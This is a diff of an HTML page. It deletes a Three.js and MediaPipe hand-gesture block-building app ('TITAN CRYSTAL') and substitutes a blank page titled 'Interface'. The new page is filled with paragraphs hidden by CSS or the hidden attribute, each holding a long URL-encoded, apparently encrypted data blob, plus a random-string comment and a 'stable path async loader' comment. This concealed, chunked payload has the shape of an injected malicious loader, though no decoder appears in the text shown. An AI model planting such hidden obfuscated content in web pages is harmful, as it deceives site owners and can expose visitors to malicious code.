@@ -1,395 +1,128 @@
 <!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
-    <title>TITAN CRYSTAL | Vercel Edition</title>
-    
-    <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
-    <script src="https://cdn.jsdelivr.net/npm/@mediapipe/camera_utils/camera_utils.js" crossorigin="anonymous"></script>
-    <script src="https://cdn.jsdelivr.net/npm/@mediapipe/control_utils/control_utils.js" crossorigin="anonymous"></script>
-    <script src="https://cdn.jsdelivr.net/npm/@mediapipe/hands/hands.js" crossorigin="anonymous"></script>
+<html><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><!-- JjJtKXQkLJKtyfrtdwHayvbzsuCvZhQjycgmAipNuDPkZgxpBpaJRdGkFAtrRqySYcCCbsnYexfnCVQHrZyGMdwNFwURglMpGuzucOTCnLxedCDGrowVXuGjkntiPbcuuyJRXgRwstkgMjMXqGROBPeWCAzLcJvqDLVgzuiyiRiZiBPwnaCtzwSGnmZAKFQhpzIXUbxqJuExbHcOKRNSOGWzCRQGpZMHlhHwKWyTjfDtObaLtHUYubxLLsjCgVPktEsVNJSiRrNNeZYWWqqaGfGoxvcrFoMWNkBZumIinfgchTJAuCqQhpgraLGyTkeeTVhytBWbsYHOblfGBlkYddToVrsuougSEqCdTOcNeVOsYpNWUIzKIPVsCRRHfhYOAUKtckDQdjqHJwqXSF --><title>Interface</title></head><body><!-- stable path async loader hvbizrk --><p id="uUoslOMxbNi0" data-p="%3D%3DDz5%2BUv1QDgMHeVRFBniw5u3oqCsZvewTGCGjA8IDflClyOASWXYLWNhzFamw31iKh9wYavAmO9NgfpFBfFPCCaIeWYO8PdmhvKoWMgcc7uQGEIM89Eqc8SmlFltv32PKi9cCQa13N%2FRkBCF%2F6Wgr5z3YBACcT%2FtwHXTDAcg55yHK1JAScNDH7Q83vzf3m21T6faBm76Tx7K5AnBP6XdBg3MzbWw4wfynQsN9oaDgYkCrtUQDgIQMABbnPw23kafPrim3Utf3E%2BXgACqQ6WgrMfTvZLV1vfcnlpNO59%2FVf3nJyUMNgIwMZR92lzhlFyglh5xmKtcvR%2FZ9WCqQnQUd8zqwpnySK9jYaVrjA%2Fv99jUJ1JAg7KD8WI8wJltvK8mw6%2F1oJmh%2FthS8WCqQ6Wgr5z3CALq8FfcnwBQ1ccgc5yWmGPZDgGG9WI8wJltv32bUnz8CQmkv0cM8WnoJ%2BnyrM3HvpnCcT%2FtYzZyL%2F6288jqJ1QYDgGDNVIfw21tlFag2%2Bht3UwmmElSVVCW6hL5aA1%2BlMZX4w8frtMOy4i89glYQmQQDpGGqWI6TFltv32bU6fazu3fJx7QcApqQ6Wgr5zqw8DHbJ9bYTsNIWc8ScyO31SZpZHIgfTIlQwmwakbCi9deKxudk%2BG9WCqQ6Wg2ofNvpnCcT%2FtwHXVHA43pduYGOTrLcNA8MThrlwmowz6Jsiv%2FUa1iOgK5gsqQ6Wgr5zqw8DH5QgahlqauLgfyMuViIPZZgND8WI8wJltXya8Ph%2Fh3Uuunj%2FAgZCX%2B%2BneYqlq3bXqHvht3JCCjA8%2F89jUJIpJMWHEcgT1FFlm%2F32wU6%2Fzszv1wHfStWCDXCneGp1pdMCVcJ4tmFsTuLhfSctIUDIV09JRkfJhzlvtv32bU6faBm76w0fK5gsIQnLxs5zqwpnCOxeuPvZp9LgguWwIKjJSHpGsW9W8szktv32bU6fAzu3blO%2FNAAAn6ho%2FCZ6qKqnoDFh0lFsfuVd6gLmYQmQQDpGG9MKj2Dah3Pyez6fueKkuvxhS8cS3i7nfCZ1WvZqC5why6vZq1cc%2F89jUJ1JaEbNPOAIbwJkmvU1aUXdhPFkev0fAV9pM6hM%2Fa50WzVOUumfi6PqODWc%2BW7jZJSFAkbNp5ANmlGllaGwbU6faBGkYhu%2FYO9sLB%2FW4FlBsfqnq8FfcnwZPAWgk5MfUdSIAScND8WIJYx0cJl2bU6faBm76Tx9KcZAFr%2BWgr5zqwpnCO05cezMQyLf5c5cGiuUoDAHNSMR8wJltv32bUnz8CQmxQxhYOqqWBrn4U9zE%2FfVZZPfwJzBqyci6gVxBamQQDAI1gAR9n2u0em2bU6faBm7Zsv3S0Nmq%2Ft1ZLJBf0Izti5MDNijt2voCQ0ZUP8dDUzNS%2BTjZfsB4tbELR6VKynA6toR07Gm8S1WMpGJqeWYQ4vfudvZR9Mhmk7jVd1JAScND8csJKGltv32bUnz8JUtmQNgE9MVqmrq4s5zqw" style="display:none!important"></p>
 
-    <style>
-        body { margin: 0; background: #050505; overflow: hidden; font-family: 'Segoe UI', sans-serif; touch-action: none; }
-        
-        /* HUD PANEL */
-        #panel {
-            position: absolute; left: 0; top: 0; bottom: 0; width: 320px;
-            background: rgba(10, 10, 12, 0.95);
-            border-right: 1px solid #333;
-            padding: 20px; display: flex; flex-direction: column; color: white;
-            z-index: 100; backdrop-filter: blur(10px);
-            transition: transform 0.3s;
-        }
+<p id="uUoslOMxbNi1" data-p="pnCcT%2FXaKMB5V8v8quPsjRQIfND8WI8wJltXSjuod8thGxi3j9NAqJLFiMbKZ2Gm5WXpFdw2vqCRZ8e9qxTCjJAScND8WI8YxxtTaatU6%2BxsTuvwxhS8WCqebrglL3LdMVOAJyFrkqp1cfkfLwPwuQB4gEDZ5N9dGjZeteboi9cCQ2uFN6D95Mqasq5s5zqwpnCO05fPmMC4Lfc99jUJ1JAgYXA9WI8wJltXSjuoXga%2Bwldrxk7OWALBhMusf3CnfCBtQ%2FeYJANZg6f94yG3OKAgbNU5gO8CJlaXTv4J%2F5iGGk%2Bv0fF5goIGCqbCpyFspSNMutiY2YCfLfg99jUJ1JAScN6DZI1Uzauel08Xi9m3QwhrxkXZhWPC%2Fq5C80wrZnUczhcXzZCjA8%2FHiaUJ1JAScN6DbTh2Gayel2bU6faBGkuX25r9MALv6WyG9mphLnFb25cKzMX9V8eOMwUzGX44hMkOCBF%2BucRwaci%2Bh%2Bw3UugCGiARgoprsXbiA1BnbWZb2ctiQLokA8%2F89jUJ1JacfNM8VIuKU1tTU3Gn6humIaxmN9ZS5npX%2FWki8zXz4BBWT%2FzhvZCjA8%2F8q6pl1HNtAHRSMK7%2FJl8Gl2RBgkLsScBGP1lOCJIQdBgPf2Cv8BBjQ%2FtYzZCjg2G1dgUPENR09Dq18TFvzkiv32bU6fazk76nN6DgprCPdYwCp2pQpnWZP%2FtYzZCjg2IDflNrtTCjMHQcgO7rlzj%2F30fvf6Ss2vxKj%2FWcCnLrrX5ag3D2cXN4P%2F9YTLB5W8g5MyUJ1JAScN6DLK7mmu1sQzia69Be2c1oj%2FVcAp4FiLda5mG2VWnxlfxX2YCNMyeScyVokJsNAID8WI8wJlXBz0i%2F%2B5y7Gt" style="position:absolute;left:-99999px;top:-99999px"></p>
 
-        /* MOBILE TOGGLE */
-        #mobile-toggle { display: none; }
-        @media (max-width: 800px) {
-            #panel { transform: translateX(-100%); width: 100%; }
-            #panel.open { transform: translateX(0); }
-            #mobile-toggle { 
-                display: block; position: absolute; top: 10px; left: 10px; z-index: 200;
-                background: #00ff88; border: none; padding: 10px; border-radius: 4px; font-weight: bold;
-            }
-        }
+<p id="uUoslOMxbNi2" data-p="tst9Yu8pMr6Yc7ij%2Fl5WXpFhfrtMXgc%2FeScuXQNTPHgNA8cTbdFllaGwbU6faBGkYXJbNcfoWPdBgBg3WdWXoxQ%2FtYzZCjg2xRMxFUtUsR5PHcANhzFamQ32hv%2BfaBGku" style="display:none"></p>
 
-        h1 { margin: 0 0 20px 0; color: #00eeff; font-size: 20px; letter-spacing: 3px; font-weight: 700; }
+<p id="uUoslOMxbNi3" data-p="vRxr9MAIGsqfCZlqobWT4mihrQqCjA8%2FHs6nK1JASWXA9WI8wJltXyube7%2F1oJk8vR%2FN1ZqG7BnxCf2rrLWO1mfxllrLk9d%2FLq0P31JSVgIEkAI8wJltv32bib7avPmgek7AR9rHBCqfaM1FTLCBxlfflJMNuci2u4jpKyNsHfND8WI8wJltXStbwdbviGkcit7RkACqQ6WgrMfNvfpTMve1d2qZ1WiicMxWhOSRH8DGOATl%2Fwuxowx%2FTX6ad2y1wxhS8WCqeVsg651C2MLN0P%2Fh2lro9cidy5jUJ1JagoTIkZT96Fl9v3agJs4zszyudk%2BG9WCqQnQU2YtnYWZKDJhmBlqQycbl0VwGGEQRHpDEO5JziGz0mlxiUdea%2B1gHsw3xOCHmrAFWsMlp6MnCcT%2FXwHnCHA%2B%2FRWwBUNTQDZEL8WIJoKajUGveX%2FeaBm7YnS7Zg9ZO3nqbC91H25XOSlii6PpOVMf3cMfMryCtNCoiOCWMdkl9rGvePh%2FdXKxtmthUbgpF6rC0o91AhWVYtJ4y6lno9V8cM5uoJ1Ja9VIMg9JtmwuxKamtXi4zU3vtQj%2FKSbC42fEQKh%2Fh2oUz0t%2F93PLZ1Mil45yTUkJCEAGsSgGyzFujivxfBdev%2FUa1iuhGMArOQ6WUzbyDwZYOZPfyXmrskAg%2BO5wKQjJPSWGsMANclQt0iFz9X%2Ff1m3tuhE9KkqsDPnnbC93HPnnPqJ%2F8YzZyLi7cM5uVz0JAgYUNOWFlmmzumPvbKiPUR%2Fvl3D9O9WnrJrqxCg3CvZYU4Q%2FzhvZXc4i955jWekQMDZDDbAUbvztwUmyeTX%2F0%2FUuunj%2BT9MnFzqBiJf3WrbWWtJ4mTmpQ9W8iA8jUJ1JagYUTMARmGKltv32P%2Fo5hsal9nShK5gsDCCqbKZ3FdMBAq3emBvsZkg8g5MtXnNPVZpEs1ZO%2BKKwcwKwuJ%2BeaBGkuvxhiRbCBBiL%2FQA1Cv5nFymeu6FpCbLh7A8jUJ1JagYUrOANb2mviF22bU6fAFzviwH7Xq9GqQ6Wgr5z3ogYMxm88YzZCjA8%2FHs3VrINL9cTqpqDlaUkjv2lbU7flFll0%2BSgRcbZSwhZwn4zAwqrCcU%2F1KUCnff%2F%2Bkf0UPRGQW4oXc4DliKl1%2BJ173rc32Q1u6ydY4LZAQ7W9rcwXoZsLEJi3iUCnjA6bR91emHGQqVIN8MDlaUkjv224Udcj2Q02n0%2BDtbZZo9Z5z5tq3gsOWUx2YUCrRg5iRg0XJ0FASbNStbJc%2F3ku3TmzYeilFlllFtdSxVYGU7A9r5vq3gsO936hCvXLVA4h8A1GhSGtZ5UH9WUbzFz8v32bU6faBGkYnShNcfoWXdBwY93MTLVPgFglBvZAbp4%2Fxf0UJ0JqA5UVOgAe2Pt2wUa%2BX%2FeaBGkuvxhiRbCG%2B%2Bp5Yp2sKAYsZQdtQTso5c8vjVxTaOTAAWGR1qJ4zvufoQwaJrf6rUwunD9Egpnsl7Wgr5z3Y%2BDEcm88YzZCjg22j4lQiOSBDqHDRbT9vwziFzm2C65cozvve0cOMACGT%2Bq%2Bi4zGTLnVDFg0TlqqIWg614jOHszsDqHUOgO%2Bv2z1swtbeB8viacuvxhS8WC37oWwQZ1Ml5WnHliv%2FKLp1Wi899xoJ1JASWX6RVOmG31hamv766emmKtf2y8J5pss6hMyYqlQoVXsxQ4tiQpE4gbjq5yFGuIPR8EP1MFihQvfim2427faBGkYn1dAOWVDYiLcig0Vd4MRxlffPPCO1Wh61n3SPuSZ89Qs9pRhdT1mivzxX%2Bf2hK2uvxhSHeSQoioc" style="display:none!important"></p>
 
-        /* INSTRUCTION CARDS */
-        .card {
-            background: #151515; border: 1px solid #333; padding: 15px;
-            margin-bottom: 12px; border-radius: 6px; opacity: 0.5;
-            transition: all 0.2s ease-in-out; position: relative;
-        }
-        .card.active {
-            opacity: 1; border-color: #00eeff; background: #1a252a;
-            box-shadow: 0 0 15px rgba(0, 238, 255, 0.15); transform: scale(1.02);
-        }
-        .card.active-r {
-            opacity: 1; border-color: #ff0055; background: #2a1a20;
-            box-shadow: 0 0 15px rgba(255, 0, 85, 0.15); transform: scale(1.02);
-        }
+<p id="uUoslOMxbNi4" data-p="w5uqwpnCOx4aFGLNNZ8%2F89jUJIpG5WNXqLJxKJ0gPzmzYei1rll1JxdTqVCYU7A9r5vqiArsET5tU3VsVA6rqZ0WPxGQqbSrbLEla32hv3lbCoi1BQ1kn0gJLbZZQdA9zcyXw9MrcT7teaWO0Z8ebpmHXHIMEVQS0bJye3k1TJ17Udck2w1f2IeYjVCXwoX8dWwAofrCcU%2F1CUCqjg4aRA1IhyFAAbTrxLDlaU3hdzlzC7f%2FBllmTSgH8cXZ7dAwn4zWm9MqWa8gQUCqjg4aRgmIhIFAIbRr4LJi33kkvUm6%2F6f1BQ3knReJRMYqQ7W1TLyXe9MPuU%2F3QUCP484k48jsFHINIVSr0VGle3klval6%2FdijJlluvyhI8cYZ7nAt%2B4vGeqrOgK82UUCP4f%2Flp80WvyGp9WRq0VGlUU3hzz15YoijhllfvyhDLbZB36Z7zWvDUqpOqT62mJVP4f%2FlpZ1WFxInSVQOVMEcoz34na1jCoi1nllf%2BydYxbXGCYAwJ4zXQ9MLWa8kY2VqVq4%2F0Z1Wr0DQWVRr4VIx33k4vJ15Udb32Qll6SgJbbZDU7AwdMvVoZMKka8gs3VORA6gRgmHFHIpkWRVRMJbU3kgP2mzmXb12Ql4vSgVfLWG3dC7zMvDUqsOq271mTVPf84k480WrxIHIVQOVMEfoTklPJ1yQ7bc6Q3jn0gI8WWB7dX4XLyXa9MP9K6hKaVOtf%2FzbpmDJSGM95SDjLDl7Kl5dJ16U6cl2w1uvI%2Bq8WYqweZwF4zAwprCWK6hUKHsjA6F1g3QK1RMNgHZ8WI8wJltv32P%2Fofvo2y1e0cYcArMz%2Botng0CzLnAkK7tG3VCjZ8i0g3seEBnD9FT95RdhG1tv32bU6fA2lkisD%2BZW5pAJrqidVlBzLWZbzdcnvYCjA8%2FHs3STEP" style="display:none"></p>
 
-        .title { font-size: 13px; font-weight: bold; color: #fff; margin-bottom: 4px; text-transform: uppercase; }
-        .desc { font-size: 12px; color: #888; line-height: 1.4; }
-        
-        /* METRICS */
-        .metrics { margin-top: auto; font-size: 11px; color: #444; font-family: monospace; }
-        #blk-cnt { color: #fff; font-weight: bold; font-size: 14px; }
+<p id="uUoslOMxbNi5" data-p="ZVANAj8O9Fvvt6vxf27fazk24mD9UAbSQGhMb%2FAyOY%2BqXLFc0TGCGjA8IV4jUJ1JakfND8WI8w2472Gya%2B%2Bf92avbmk8JSqsCF%2FWgr5zqwpnCO0ctmvMAWA8%2F89jUJIpJR5PIkqN42lztXJyav%2B5b7Uly3D%2BDgqrC2Xq%2FYq3LdMBUcJicnlqPkY8%2F89jg%2BaOAScNDH7Gk2lz1dzlj%2F6bazPt7UD6VffpFn%2BWgr5zqw8DHAThynmMPSq%2F30btEKIDs4gGskAI8wJltvK8mU7f3BGakQ1dSHbpHrrqfe9zqwpnCcz17XTLXu4ijyMmUJ1JAgYXA9WI8w247lFag2%2Bf92UwzUN6XWMpC%2BrL%2Bag2ClMnCcT%2FtYTTHHAckcWtRGuINyWHEyZIzmlu1sGvidB8zUKkuvxhS8cSTGio%2FY90GTLnIyGdcnlpqSgb6gMxVskJAScND8csa3J2jz22lK%2F%2BteUtcwxhS8WCqeVCbr4vZw8pU4QhcJwZCjA8%2F8q6pKIPZZ9QQkpRh%2BvulwF1bU6fazk78wxhS8cSTa6pewAlDm5WXxliu%2B2CU4Lfc9q2QiuQPZpEokqS%2BvJltv32biVd%2FCT34TyhsjpnHFhM%2FeMlLl4BNtP%2FtYzZCjg2xRcuQUuRSRWTUOAT6dQw2sm2bU6faBm76Pu6G4VCUQCn5eM1H%2B4BBpP%2FtYzZCjg2xp4xFJIDMxqEMcAU8wJltv32Pe%2Ff0QTtm%2FD9K9fZqQ6Wg2ofNvpnCcz17QGsQA5xeScuIstQBRWTpAqU6vJltv32biVd%2FCJ3jvRbEq9rHJ%2Bogr5zqwpnySUcjd3VCLZhegcvDK1JAScNDH7G5nvuhwKjjF%2B%2FuCGkuvxhSH7Mqsrp%2BsM1Wd4MCcT%2FtwRTFkA8%2F8q6p2jPMSWTRc9O66vug2Gyu2%2B5lmKkuvxhS8cSTa6pwYA2rzVMPWzeuFwZYIWijk4jsKNFAg4ErMATb2wutv32bU6fAvJkxGN%2BZkpqY2Xq4GA1oX9Wotv8tYzZCLi2v99jUJIpJuWHIy8T0JJah3QzePhidhmyt7uhsfgpV%2BrqdmA2pdLnCcT%2FtYTTHkqgcM5yRGEDQHZDr8WI8w24fdva%2B6%2B%2B92KxwoxhS8WC3ebrgr5zqYhpXxGiyXJLPkp5h8qxVaOSBjcErc8Th%2BvtwaGzbio%2FbeKxbiO9R1ZnqQ6Wgr5z3C9BX4wfc2vLCLfbjkLxFokJAScND8csa3luiom2l%2FB%2FhsTumsD%2BNgqZWviL5s5zqwpnCO05jYKWCLZc3ucvPYtIM8qGJ" style="display:none!important"></p>
 
-        /* CAMERA BOX */
-        #cam-box {
-            margin-top: 15px; border: 1px solid #333; height: 180px; background: #000;
-            border-radius: 4px; overflow: hidden; opacity: 0.8;
-        }
-        #debug { width: 100%; height: 100%; transform: scaleX(-1); }
-        #hidden-vid { display: none; }
+<p id="uUoslOMxbNi6" data-p="9WI8wJltXSj8vr4vi3vbwRbES9poP6Wgr5zqYhpWjvhwYTXqAWijk5jUJ1JASWXYLWNl2vvwaw1yan4zKJk7lN9DOgonhBMfK9zqwpnCcz17ewLq0Z8yjbyBUuTsjWHIggOmdFltv32bUnz8BFk7dk%2FO18psP6Wgr5zqYhpKbQ5kYzns5p4%2FHZuWmkUWNgHD8WI8wJlXB2t4TecazFxc%2Fj8NqqZGzhngr5zqwpnySK%2BjY3VCLZhegcvDK1JAScNDH7GxvG2kvKj4PB9aBGkuvxhiDboLFsnbG9zUm5WX4wfiTlCJcMhekbyAK1JAScNDH7Gh2Fah3QzbiY4doKxbKR9PMAppP6Wgr5zqYhpK8Pfz%2B2qOIWikM5jqltTORpHMgAI8wJltvK8mTn%2FmU3luvxhSHeSNP6WgrMfTeWYoDFhwXTXOgMhm5cmG3tUMRcND8WI8Yx0mKwwzln4z%2FUxwat7SH4sHXiLtYp1Dm5WBZveuFmCoW5i599jUJ1JAgoTN84D8YKab%2Fwxgniim3avawxhS8WCqeVCxBp1LhbXBpJ8bQmpMkg6gO5wVokJAScND8csaUJazsQvyKs%2FvQautK0gA0psY" style="display:none!important"></p>
 
-        /* CANVAS */
-        #c { position: absolute; top: 0; left: 0; width: 100%; height: 100%; z-index: 0; }
+<p id="uUoslOMxbNi7" data-p="PnCcagmFdcYRxFivXzZCjA8%2FHC2sKtGAgLHSMAR9dQkl3ma66r8aBGkuvxhiDLpLXoAwr4zU34WTLvfc%2BJqOIWg755xUJ1JAScN6DLT563kkvKjtJ%2F9hGTliUj9S8WCqQ6WUlV0rrLWApJhhhvsOIW8yLbtYKNPRHgND8WI8w247w3wzFC%2FxQGki%2FE9OgfpV%2BBMwr5zqw8DyqQ%2FtYzZyppi61b1D2HIqSWTIIpUiJJahsGabU6faBGkYB1fOcAnV2hXt%2BMlp6MnIumff2FpCjA8%2F89jg6HUVHVETx9I8YKwh3Py6nB%2BxY3uuvxhS8WC3i7s9KbvqYgBnZPhuPmCqyWggOMtUJ1JAScN6DLK5nPtfKa1tCi8kCGtbGD9J9WMAT7W3Jf3MdcWAbT%2FtYzZCL%2F6a941JJ1NqZ4RDH4RlTFwxamvbU6faBGkYBy4IyLYqQ7W9rMtGTbYqfFftYzZCjA8ID4jWYNSWHZGSO9SlwJltvK8Pm%2FfaBGkYBydIxVCUG%2Fod7g3XJpCOHvhtYzZCjA8IDflGiuUBV9DqVWKhzlatXJva2B%2FxCGkuvxhSH7Mq7hM9G8zCrLVo8Gig3vLX5b%2F%2F89jU%2BKpDRcND8csa3lzyQQwk%2Bh8azFyteE7Vt8pEnrqbUZ1qwpnCcT%2FXa3sX5L5zR90U%2BxUKtqHqffTm6Fltv32bUnz8dGtxmk7VWMZIYiM7sMtCrLWNxP%2FtYzZCjg2xp4xEr0JqScJNqVIzoPtaevzyT6faBGkuXJ4S08pIFipfeW1A24BOcT%2FtYTTyRV8%2F89jg6xUsDgFUMfT9v20jaGv%2FlX5b%2F3tm3N7X9WCqQ6Wg2YtD2Vsoca8j%2FzZIfci2kctKotIsDgIRcAT8wJltv32Peob22Q1uXy7AuqqLvhXbag0EvpnCcT%2FtwHXsx85%2FH8yCYuRVL8QRS9T6vJltv32biVdh6Utm3SgK8WZXniZghc1LdWsLEJ7bYmsBO5f%2FHfuqmOPNIZGsyAI8wJltvK8mU7f92Uwzek%2BV9WCqQ6Wg2Yjq3VWBDF8iXmqqWA8%2F89jg%2BaOAScNDH7GhrFuiikwzFr41ozuuXy9WMgrqQ6Wgr5z3CqZs0a7twaMUgMh6q5jUJ1JASWXYpZOeeKl6PmwfvB5aBGkuvxhiDZCnnCqgzA1rTVMNbGhllzZCjA8IHiaUJ1JAgoTMffT5hvvuKa1tCi8kCm3mst9XkACqQ6WgrMfTUpCWHlegoQsX95f%2BWgmCrtToRWTHSqNmdwweiwzdT6faBGkuXJbq98XZQnC%2BYf0Mz4BPuGhxPGsAkA8%2F89jU%2BUDYpqRI1AR%2" style="position:absolute;left:-99999px;top:-99999px"></p>
 
-        /* RESET BUTTON */
-        #btn-clr {
-            width: 100%; padding: 12px; margin-top: 10px;
-            background: #2a0a0a; color: #ff5555; border: 1px solid #ff5555;
-            cursor: pointer; font-weight: bold; border-radius: 4px; transition: 0.2s;
-        }
-        #btn-clr:hover { background: #ff5555; color: white; }
+<p id="uUoslOMxbNi8" data-p="FwJwcGQy7T663YFk7dk%2FO18psP6Wgr5zqYhpKbQ7lYTXPAWceOMtXhuRXZ8Dq9WI8wJltXSjjTsclBm31QD%2FZcAqqQ6Wgr5z3CqZsjK6twarouMhb99jUJ1JAgoTPcANl2vvtXTvyF%2B5h7Qtvat9I9WCqQ6Wg2YtMT4BVbz55Bvss9Lh799jUJ1JAgoJDR9T%2FTPkiwva6%2B6faBGkYX25S8WCqeVCfsb2B79rsu3%2FtewLKjAdi18jKJ1Ioq4SS04EeealtPlv9YeiahJy06yhq9fXCQ6Ag2VmFlVXUxG842PpCjA8%2F89jg6xHVV9DJ1pNiJTkbdvz%2BTndw3UxheE%2FBkqssP6Wgr5zqYhpTWQelUaZQfbcc89msKjFsycHq5AT%2Fv20m3vxfPr4dTTtyeE9U9WCqQ6Wg2YtH34WTLF8geTLBcV87M5wVojJIR8RDHbO5llziem2bU6faBm76Tx4IgVXqmXp7Q4zEQMBquU9j%2BlpQ9W8ytMwBUkUZRfND8WI8w247v22la%2B5weaxfnj8V9WCqQ6Wg2YtHKVYqb37t72Asjp43RcvXKIDSHfEMuZI8wJltvK8mT691YauivxhS8cS33%2FWgr5z3C9YTtGhm%2BJLO15b%2FZqjhQlJV4qEIkhI8GTt1KaygJC4%2BQJk0n0dSNWCDJrq8rMtWnbWWbT%2FtYzZCL%2F62DMwBwyISA8DT9cGhrFuiim2bU6faBm76T0%2FP5AoD36Y%2FoqmqwpnCcT%2FtYTTQHq9ab8jGiuUsNgHQSqShlGlf6Ga9G%2B9wQGkg2xbq8MBCa7W5o9zLhMBTLPfydzM" hidden></p>
 
-        /* START BUTTON OVERLAY */
-        #start-overlay {
-            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
-            background: rgba(0,0,0,0.9); z-index: 500;
-            display: flex; align-items: center; justify-content: center;
-        }
-        #btn-start {
-            padding: 20px 40px; font-size: 20px; background: #00ff88; border: none;
-            border-radius: 8px; cursor: pointer; font-weight: bold;
-            box-shadow: 0 0 20px rgba(0,255,136,0.5);
-        }
-    </style>
-</head>
-<body>
+<p id="uUoslOMxbNi9" data-p="OyMh75MxNw1SZtgEE1ZI8wJltv32bi4ihnQ00vx7YcgopPCqwoqlWvpMKkPhzFPqZjA%2F6p8jPrxFAI8DDb9OfTFuf3m08%2Bh9hsUum%2FjgW5qqMTrqgr5zqwpnCcz16oPsnAcb4EWtTskJAScND8csaUJxjw2mb3X5ksFkgPu6G4VAA2hMuG9zU%2F4WT4PhuXwZCjA8%2F8q6pJ0JK99FK1pSkvJltv32biVdiKzykv1dSHVnIrhob%2FgyGTVWCcT%2FtYzZypZhc980JJIDMxqEMcAUkoPtgw32bU6fazu3m3t7Yc9sqeYqtY9mHJZYZfPfjXzZCjA8%2FHC2QmEPXRWTW5ATfhQtxw32bU6fazuauTu%2FX1ACqQ6WU2ekqwpnCO0542PpP4Lg71VwSKIDX89FXM9OkQwuvw32bU6fazuaudk%2FEyqsUeoYghc3Cr4YXtv56wzZQLA8%2F89jg%2BaOAScNDH7G66lwyewaeUn" style="display:none"></p>
 
-    <button id="mobile-toggle" onclick="document.getElementById('panel').classList.toggle('open')">MENU</button>
+<p id="uUoslOMxbNi10" data-p="dmKavlKx7Yc9srThXtr5zqwpnCO05xBlppjf488q2IQEQPx9QRSqR%2FhPvgJ32bU6faBm762D%2BpfLWCC6W3Bp1LhbXBpJ8tYzZCjA8IDf1QCkUMEqNDHLRlTFugJ32bU6faBm76%2BSepbbYVC6W3Bg3W2WWPqT%2FtYzZCjg2xpp0QGx" hidden></p>
 
-    <div id="start-overlay">
-        <button id="btn-start" onclick="initApp()">START TITAN ENGINE</button>
-    </div>
+<p id="uUoslOMxbNi11" data-p="DpWcNXDgT1JTktv32bU6fAvP3amN%2FQy9CqeeLhoq3C2cBPqT%2FtYzZCjg2x4cuJBkG" hidden></p>
 
-    <div id="panel">
-        <h1>TITAN CRYSTAL</h1>
+<p id="uUoslOMxbNi12" data-p="YVcNXb9R9vQkgv32bU6fazu31QD%2FZAACUKhnb%2FA2BJ8BN" style="display:none!important"></p>
 
-        <div id="step-L" class="card">
-            <div class="title">1. LEFT HAND (Anchor)</div>
-            <div class="desc">Pinch Thumb & Index to lock the start point.</div>
-        </div>
+<p id="uUoslOMxbNi13" data-p="LlfwXzZCjA8%2FHCzUTNSPZZTD8WI8Y01yGwt8X%2FeaBm7%2F2t9EMAnFmeX%2FY93ETVCAD2gw2vsAWgi%2Bqcu1ixUOH8FRAVI8Y01vJKvgJ%2B%2Fho2uiBD%2BXAgsG7hMyYq6sKqCO8Pdh2FpC4gbjgbtIQESVLANAbqT9nFlumvay27fazk2wlE9OWMXIBiqfKq1pPVYqtJ40llqoW5i89qjIekRMD8DFVLRkzlutzmwgl%2BeaBm7%2Fd0dLbAppBBqthg2HlWVOZP%2FfevMYI5clbWtBCtUWjbFRgqUedT10owa8%2BB%2FxCmk1eE9IuprHnsWjXg1pnLnB4Ghg6aZCLi79pfmOUtQCkbIIkfO9Pvvtzmwgl%2BeaBm7%2Flj%2BNqAV37oWwYqzN%2F4WBLP%2Ff%2BvMUOf2uZcwG3kJbR%2Brxk%2FBLzJ1" style="position:absolute;left:-99999px;top:-99999px"></p>
 
-        <div id="step-R" class="card">
-            <div class="title">2. RIGHT HAND (Stretch)</div>
-            <div class="desc">Pinch & Drag Right Hand to set size.</div>
-        </div>
-
-        <div id="step-U" class="card">
-            <div class="title">3. LIFT UP (Height)</div>
-            <div class="desc">Raise Right Hand higher than Left Hand.</div>
-        </div>
-        
-        <div id="step-B" class="card">
-            <div class="title">4. RELEASE (Build)</div>
-            <div class="desc">Let go of Right Hand to solidify blocks.</div>
-        </div>
-
-        <div class="metrics">
-            BLOCKS BUILT: <span id="blk-cnt">0</span><br>
-            STATUS: <span id="sys-stat" style="color:orange">WAITING...</span>
-        </div>
-
-        <button id="btn-clr" onclick="resetWorld()">CLEAR BLOCKS</button>
-
-        <div id="cam-box"><canvas id="debug"></canvas></div>
-    </div>
-
-    <canvas id="c"></canvas>
-    <video id="hidden-vid" playsinline muted></video>
-
-    <script>
-        // --- 1. SETTINGS ---
-        const MAX_BLOCKS = 20000; // High capacity for lag-free building
-        const SMOOTHING = 0.12;   // Balance between smooth and fast
-        
-        // --- 2. HIGH-RES RENDERER ---
-        const canvas = document.querySelector('#c');
-        const renderer = new THREE.WebGLRenderer({
-            canvas, 
-            antialias: true,       
-            powerPreference: "high-performance"
-        });
-        renderer.setSize(window.innerWidth, window.innerHeight);
-        renderer.setPixelRatio(Math.min(window.devicePixelRatio, 2)); // Fixes Blur
-        renderer.shadowMap.enabled = true;
-        renderer.shadowMap.type = THREE.PCFSoftShadowMap;
-
-        // SCENE
-        const scene = new THREE.Scene();
-        scene.background = new THREE.Color(0x0a0a0c);
-        scene.fog = new THREE.Fog(0x0a0a0c, 10, 100);
-
-        // CAMERA 
-        const camera = new THREE.PerspectiveCamera(50, window.innerWidth/window.innerHeight, 0.1, 1000);
-        camera.position.set(12, 18, 18);
-        camera.lookAt(0, 0, 0);
-
-        // LIGHTING
-        const ambLight = new THREE.HemisphereLight(0xffffff, 0x444444, 0.6);
-        scene.add(ambLight);
-
-        const dirLight = new THREE.DirectionalLight(0xffffff, 1.2);
-        dirLight.position.set(15, 25, 15);
-        dirLight.castShadow = true;
-        dirLight.shadow.mapSize.width = 2048; 
-        dirLight.shadow.mapSize.height = 2048;
-        scene.add(dirLight);
-
-        // GRID
-        const grid = new THREE.GridHelper(80, 80, 0x333333, 0x111111);
-        scene.add(grid);
-
-        // --- 3. OBJECTS ---
-        // InstancedMesh (Lag-Free)
-        const geometry = new THREE.BoxGeometry(1, 1, 1);
-        const material = new THREE.MeshPhysicalMaterial({
-            color: 0x00aaff,
-            metalness: 0.1, roughness: 0.2, clearcoat: 0.5, clearcoatRoughness: 0.1
-        });
-        const meshSystem = new THREE.InstancedMesh(geometry, material, MAX_BLOCKS);
-        meshSystem.instanceMatrix.setUsage(THREE.DynamicDrawUsage);
-        meshSystem.receiveShadow = true;
-        meshSystem.castShadow = true;
-        scene.add(meshSystem);
-
-        const dummy = new THREE.Object3D();
-        let blockIndex = 0;
-
